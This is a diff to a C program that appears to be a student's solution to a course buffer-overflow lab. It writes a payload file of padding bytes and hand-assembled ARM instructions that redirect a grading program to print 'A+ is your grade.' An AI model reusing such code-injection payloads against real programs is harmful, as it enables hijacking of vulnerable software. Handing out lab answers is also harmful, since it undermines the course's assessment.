@@ -10,12 +10,12 @@
 int main() {
     FILE* psFile;
     unsigned int adrCode;
-    unsigned int movCode;
-    unsigned int storeCode;
+    unsigned int branchlinkCode;
     unsigned int branchCode;
     unsigned long targetAddr = 0x42006c;
     int buffer;
     char name[] = "Vince & Rash";
+    char grade[] = "A+ is your grade.";
 
     psFile = fopen("dataAplus", "w");
 
@@ -24,20 +24,17 @@ int main() {
     for (buffer = 13; buffer < 20; buffer++) {
         fputc(0x41, psFile);
     }
-
-    adrCode = MiniAssembler_adr(0, 0x420044, 0x42006c);
+    
+    adrCode = MiniAssembler_adr(0, 0x420065, 0x420076);
     fwrite(&adrCode, sizeof(unsigned int), 1, psFile);
 
-    movCode = MiniAssembler_mov(1, 65);
-    fwrite(&movCode, sizeof(unsigned int), 1, psFile);
+    branchlinkCode = MiniAssembler_bl(0x400670, 0x42007a);
+    fwrite(&branchlinkCode, sizeof(unsigned int), 1, psFile);
 
-    storeCode = MiniAssembler_strb(1, 0);
-    fwrite(&storeCode, sizeof(unsigned int), 1, psFile);
-
-    branchCode = MiniAssembler_b(0x40089c, 0x420078);
+    branchCode = MiniAssembler_b(0x4008b0, 0x42007e);
     fwrite(&branchCode, sizeof(unsigned int), 1, psFile);
 
-    for (buffer = 36; buffer < 48; buffer++) {
+    for (buffer = 42; buffer < 48; buffer++) {
         fputc('A', psFile);
     }
 
